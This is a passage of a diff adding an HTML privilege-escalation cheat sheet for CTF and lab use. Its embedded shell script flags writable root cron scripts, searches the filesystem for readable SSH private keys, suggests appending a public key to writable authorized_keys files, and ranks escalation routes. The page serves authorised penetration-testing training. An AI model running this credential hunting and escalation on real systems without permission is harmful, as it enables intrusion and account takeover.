+  printf '%s--- %s ---%s\n' "$BOLD" "$c" "$RST"
+  cat "$c" 2&gt;/dev/null
+done
+note "Scripts referenced by root cron that are writable by you = instant root:"
+# Pull script paths out of crontab files and test writability
+grep -rhoE '/[^[:space:]]+\.(sh|py|pl)' /etc/crontab /etc/cron.d/ 2&gt;/dev/null | sort -u | while IFS= read -r s; do
+  [ -e "$s" ] || continue
+  if [ -w "$s" ]; then flag "WRITABLE cron script: $s"
+  else note "cron script (not writable): $s"; fi
+  # also flag if its directory is writable (wildcard / replace tricks)
+  sd=$(dirname "$s")
+  [ -w "$sd" ] &amp;&amp; flag "WRITABLE dir holding cron script: $sd"
+done
+command -v pspy &gt;/dev/null 2&gt;&amp;1 &amp;&amp; note "pspy is present -- run it to catch hidden/time-based jobs." \
+  || note "pspy not on target: upload it to catch cron jobs that aren't in crontab files."
+
+# ---------------------------------------------------------------------------
+hdr "STRAY CREDENTIALS &amp; SSH KEYS"
+note "Private keys / creds left on disk are reused far more often than they should be."
+find / \( -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' -o -name 'id_dsa' \) -readable 2&gt;/dev/null \
+  | while IFS= read -r k; do flag "readable private key: $k"; done
+# Writable authorized_keys = add your own key
+for ak in /root/.ssh/authorized_keys /home/*/.ssh/authorized_keys; do
+  [ -w "$ak" ] 2&gt;/dev/null &amp;&amp; flag "WRITABLE authorized_keys: $ak  -&gt; append your pubkey"
+done
+note "Also grep configs/history manually: ~/.bash_history, *.conf, *.php, .git, backups."
+
+# ---------------------------------------------------------------------------
+hdr "KERNEL &amp; DISTRO  (last-resort kernel-exploit check)"
+uname -a 2&gt;/dev/null
+[ -r /etc/os-release ] &amp;&amp; grep -E 'PRETTY_NAME' /etc/os-release
+note "Only reach for kernel exploits after config vectors are exhausted (instability risk)."
+
+# ---------------------------------------------------------------------------
+hdr "SUMMARY"
+note "Prioritise every ${RED}[!]${RST}${YEL} line above, roughly in this order:"
+cat &lt;&lt;'EOF'
+    1. sudo rights / your group memberships      (cheapest, safest)
+    2. UNOWNED or oddly-placed SUID binaries      (the custom-binary path)
+    3. Dangerous capabilities
+    4. Writable sensitive files / cron scripts    (write = control)
+    5. Modified package files (tampered configs)
+    6. Stray credentials / SSH keys
+    7. Kernel exploit                             (only if nothing else works)
+EOF
+note "This tool surfaces candidates. Confirm each against GTFOBins/HackTricks before firing."
+</code></pre>
+    </div>
+  </details>
+</div>
+
+<style>
+footer{margin:28px 0 12px;padding-top:16px;border-top:1px solid var(--line);color:var(--dim);font-size:12.5px}
+footer .warn{color:var(--t-yellow)}
+footer code{color:var(--cmdink)}
+</style>
+<footer>
+  <p class="warn">Use only on systems you are authorised to test: HTB and PG labs, your own VMs, or an engagement with written permission.</p>
+  <p>References: <a href="https://gtfobins.github.io" target="_blank" rel="noopener">GTFOBins</a> for SUID and sudo escapes, HackTricks for the full checklist, PEASS-ng (LinPEAS) and pspy for tooling. The three checks that solve most boxes: <code>sudo -l</code>, the SUID find, and GTFOBins.</p>
+</footer>
+
+</main>
+</div>
+
+<script>
+function copyText(txt, btn){
+  navigator.clipboard.writeText(txt).then(()=>{
+    const old=btn.textContent; btn.textContent="copied"; btn.classList.add("done");
+    setTimeout(()=>{btn.textContent=old;btn.classList.remove("done");},1400);
+  }).catch(()=>{ btn.textContent="select"; });
+}
+document.querySelectorAll('.cmd').forEach(box=>{
+  const code=box.querySelector('code'), btn=box.querySelector('.copy');
+  if(code&&btn) btn.addEventListener('click',()=>copyText(code.innerText.trim(),btn));
+});
+document.querySelectorAll('.copy[data-target]').forEach(btn=>{
+  btn.addEventListener('click',()=>{
+    const el=document.getElementById(btn.dataset.target);
+    if(el) copyText(el.textContent,btn);
+  });
+});
+/* anomaly-enum.sh is embedded inline above, so copy works with no network or same-origin fetch */
+</script>
+</body>
+</html>
